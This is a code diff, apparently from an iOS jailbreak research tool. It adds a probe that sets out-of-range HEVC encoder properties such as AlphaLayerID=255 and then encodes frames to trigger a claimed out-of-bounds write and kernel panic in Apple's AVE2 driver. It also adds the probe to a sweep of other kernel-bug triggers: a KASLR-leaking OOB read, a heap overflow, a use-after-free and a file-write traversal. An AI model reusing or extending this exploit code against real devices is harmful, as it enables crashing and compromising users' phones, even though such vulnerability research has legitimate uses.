@@ -5218,6 +5218,96 @@ static void ave_ntl_probe(void)
     sum_line("ave2ntl: all NTL cycles done - kernel alive");
 }
 
+// ===== AVE2 Hcamael-family OOB write probe (112468/112469/112470) =====
+// ios26-jb got KERNEL PANIC CONFIRMED on 26.6.2 via
+// RequiredHEVCVideoParameterSetAlphaLayerID=255 -> deferred DART fault.
+// Fixes landed 26.7.2 only -> LIVE on 18.7.8. Port of ave2_oob_poc Tier2
+// + encode trigger. May panic.
+static void ave_alpha_cb(void *ctx, void *rf, OSStatus st,
+                         VTEncodeInfoFlags fl, CMSampleBufferRef sb) {}
+
+static void ave_alpha_probe(void)
+{
+    log_line("[i] avealpha: Hcamael OOB write probe start\n");
+    sum_line("avealpha: AVE2 alpha-layer OOB probe start");
+
+    // property acceptance sweep first (cheap, no encode)
+    static const struct { const char *key; int vals[6]; int n; } props[] = {
+        { "RequiredHEVCVideoParameterSetAlphaLayerID",
+          {0, 32, 62, 63, 64, 255}, 6 },
+        { "RequiredHEVCSequenceParameterSetRepFormatIndex",
+          {0, 1, 2, 3, 10, 255}, 6 },
+        { "NumberOfSlices", {1, 4, 16, 64, 256, 1000}, 6 },
+        { "ChromaQPIndexOffsetMultiPPS", {0, 3, 5, 6, 10, 255}, 6 },
+        { "log2_max_minus4", {0, 4, 8, 12, 13, 28}, 6 },
+    };
+    for (int p = 0; p < 5; p++) {
+        VTCompressionSessionRef s = NULL;
+        OSStatus st = VTCompressionSessionCreate(
+            kCFAllocatorDefault, 320, 240, kCMVideoCodecType_HEVC,
+            NULL, NULL, NULL, ave_alpha_cb, NULL, &s);
+        if (st != noErr || !s) { sum_line("avealpha: create fail %d", (int)st); return; }
+        VTSessionSetProperty(s, kVTCompressionPropertyKey_RealTime,
+                             kCFBooleanTrue);
+        for (int i = 0; i < props[p].n; i++) {
+            CFStringRef k = CFStringCreateWithCString(NULL,
+                props[p].key, kCFStringEncodingUTF8);
+            ps = VTSessionSetProperty(s, k,
+                (__bridge CFTypeRef)@(props[p].vals[i]));
+            CFRelease(k);
+            sum_line("avealpha: %s=%d st=%d%s", props[p].key,
+                     props[p].vals[i], (int)ps,
+                     props[p].vals[i] >= 63 ? " ***OVER***" : "");
+        }
+        VTCompressionSessionInvalidate(s);
+        CFRelease(s);
+    }
+
+    // encode trigger: AlphaLayerID=255 session + frames (panic path)
+    for (int round = 0; round < 3; round++) {
+        VTCompressionSessionRef s = NULL;
+        OSStatus st = VTCompressionSessionCreate(
+            kCFAllocatorDefault, 320, 240, kCMVideoCodecType_HEVC,
+            NULL, NULL, NULL, ave_alpha_cb, NULL, &s);
+        if (st != noErr || !s) break;
+        VTSessionSetProperty(s, kVTCompressionPropertyKey_RealTime,
+                             kCFBooleanTrue);
+        VTSessionSetProperty(s,
+            CFSTR("AllowTemporalCompression"), kCFBooleanTrue);
+        VTSessionSetProperty(s,
+            CFSTR("AllowFrameReordering"), kCFBooleanTrue);
+        VTSessionSetProperty(s,
+            CFSTR("RequiredHEVCVideoParameterSetAlphaLayerID"),
+            (__bridge CFTypeRef)@(255));
+        VTSessionSetProperty(s,
+            CFSTR("RequiredHEVCSequenceParameterSetRepFormatIndex"),
+            (__bridge CFTypeRef)@(255));
+        VTSessionSetProperty(s,
+            CFSTR("ChromaQPIndexOffsetMultiPPS"),
+            (__bridge CFTypeRef)@(255));
+
+        CVPixelBufferRef pb = NULL;
+        CVReturn cr = CVPixelBufferCreate(kCFAllocatorDefault, 320, 240,
+            kCVPixelFormatType_420YpCbCr8BiPlanarFullRange,
+            (__bridge CFDictionaryRef)@{
+                (id)kCVPixelBufferIOSurfacePropertiesKey: @{} }, &pb);
+        if (cr == kCVReturnSuccess && pb) {
+            VTCompressionSessionPrepareToEncodeFrames(s);
+            for (int i = 0; i < 8; i++) {
+                VTCompressionSessionEncodeFrame(s, pb,
+                    CMTimeMake(i, 30), kCMTimeInvalid, NULL, NULL, NULL);
+            }
+            VTCompressionSessionCompleteFrames(s, kCMTimeInvalid);
+            CVPixelBufferRelease(pb);
+        }
+        VTCompressionSessionInvalidate(s);
+        CFRelease(s);
+        sum_line("avealpha: encode round %d done - kernel alive", round);
+    }
+    sum_line("avealpha: done - kernel alive");
+    log_line("[i] avealpha: done\n");
+}
+
 // ===== CVE-2026-64747 AppleAVE2 wire-format probe (macOS PoC -> iOS 18.7.8) =====
 // macOS 26.6 / AppleAVE2 905.x wire format is RE'd in CVE-2026-64747 repo:
 //   sel1 create  = 0x920-byte struct, version @+0x28, encType @+0x918
@@ -5884,6 +5974,7 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(aks_oob_probe);         // 65343 AppleKeyStore OOB read -> KASLR
         SWEEP_PHASE(pfroute_probe);        // 20698 PF_ROUTE GENMASK heap overflow - may panic
         SWEEP_PHASE(ave_ntl_probe);        // 112705 AVE2 NumberOfTemporalLayers OOB - may panic (videocodecd)
+        SWEEP_PHASE(ave_alpha_probe);      // 112468/9/70 Hcamael OOB write (panic CONFIRMED on 26.6.2) - may panic
         SWEEP_PHASE(getattrlist_oob_probe); // 65349 getattrlist slot51 OOB write - may panic
         SWEEP_PHASE(iogpu_uaf_probe);       // 64788 IOGPUFamily kalloc.256 UAF via Metal - LAST (app-abort risk)
         SWEEP_PHASE(mediaremoted_probe);  // 43723 mediaremoted traversal file-write (mobile)
